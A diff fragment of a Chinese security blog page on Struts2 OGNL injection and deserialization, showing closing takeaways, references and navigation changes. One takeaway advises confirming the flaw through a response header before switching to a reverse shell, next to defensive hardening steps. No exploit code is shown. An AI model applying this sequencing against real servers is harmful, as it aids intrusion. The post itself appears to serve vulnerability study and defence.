+它只会体现在 <code class="language-plaintext highlighter-rouge">Location</code> 头里，不会执行任何命令。</li>
+  <li><strong>执行与回显分离</strong>：能用响应头判断就别急着执行命令；
+确认存在后再换成反弹 shell。</li>
+  <li><strong>防守方要做的事</strong>：升级 Struts2、关闭 dev mode、给输入加字符白名单、限制 OGNL 静态方法访问。</li>
+</ol>
+
+<hr />
+
+<h2 id="参考">参考</h2>
+
+<ul>
+  <li><a href="https://struts.apache.org/security/">Apache Struts 官方安全公告</a>（{:target=”_blank”}）</li>
+  <li><a href="https://struts.apache.org/docs/s2-001.html">S2-001 官方说明</a>（{:target=”_blank”}）</li>
+  <li><a href="/about/Dynamic-analysis-of-java-framework-code/">Java 框架代码动态调试分析</a>（{:target=”_blank”}）</li>
+  <li><a href="/about/javaDeser/">Java 反序列化基础</a>（{:target=”_blank”}）</li>
+  <li><a href="https://bin4xin.github.io/blog/2020/structs-2-vuln-poc/">原始 POC 记录：Apache-Struts2框架漏洞复现</a>（{:target=”_blank”}）</li>
 </ul>
 
 				</div>
@@ -1009,32 +1408,22 @@
                     <span class="toc-category-label">
                         同一研究下的其他文章
                     </span>
-                    <span class="toc-category-count">4 / 5</span>
+                    <span class="toc-category-count">1 / 3</span>
                     <div class="toc-category-list">
                         
-                            <a class="toc-category-item " href="/about/JRMP-Gadget/">
-                                <span class="toc-category-index">1</span>
-                                JRMP-Gadget
-                            </a>
-                        
-                            <a class="toc-category-item " href="/about/ToDa-OA-VulnPoc-by-java-analysis/">
-                                <span class="toc-category-index">2</span>
-                                通达OA利用代码分析
-                            </a>
-                        
-                            <a class="toc-category-item " href="/about/Research-on-Webshell-Attack-of-Shiro-Framework-Based-on-Memory/">
-                                <span class="toc-category-index">3</span>
-                                基于内存的Shiro框架Webshell攻击研究
-                            </a>
-                        
                             <a class="toc-category-item active" href="/about/Struts2Deser/">
-                                <span class="toc-category-index">4</span>
+                                <span class="toc-category-index">1</span>
                                 Struts2Deser
                             </a>
                         
-                            <a class="toc-category-item " href="/about/ALL-SQL-INJECTION-ANALYSIS/">
-                                <span class="toc-category-index">5</span>
-                                SQL注入原理分析
+                            <a class="toc-category-item " href="/about/javaDeser/">
+                                <span class="toc-category-index">2</span>
+                                javaDeser
+                            </a>
+                        
+                            <a class="toc-category-item " href="/about/ShiroDeser/">
+                                <span class="toc-category-index">3</span>
+                                ShiroDeser
                             </a>
                         
                     </div>
@@ -1046,7 +1435,15 @@
         <h2 class="toc-heading" id="in-this-article">在本文中</h2>
         <nav class="toc-nav" aria-labelledby="in-this-article">
             <ul id="toc" class="section-nav">
-<li class="toc-entry toc-h2"><a href="#分享struts2反序列化">分享：Struts2反序列化</a></li>
+<li class="toc-entry toc-h1"><a href="#struts2-deser">Struts2 Deser</a></li>
+<li class="toc-entry toc-h1"><a href="#零struts2-框架的简介和相关用途">零：Struts2 框架的简介和相关用途</a></li>
+<li class="toc-entry toc-h1"><a href="#一struts2-表达式注入--反序列化分析">一：Struts2 表达式注入 / 反序列化分析</a></li>
+<li class="toc-entry toc-h1"><a href="#二为什么写这样的代码">二：为什么写这样的代码</a></li>
+<li class="toc-entry toc-h1"><a href="#三反序列化实战">三：反序列化实战</a>
+<ul>
+<li class="toc-entry toc-h2"><a href="#参考">参考</a></li>
+</ul>
+</li>
 </ul>
         </nav>
     </div>
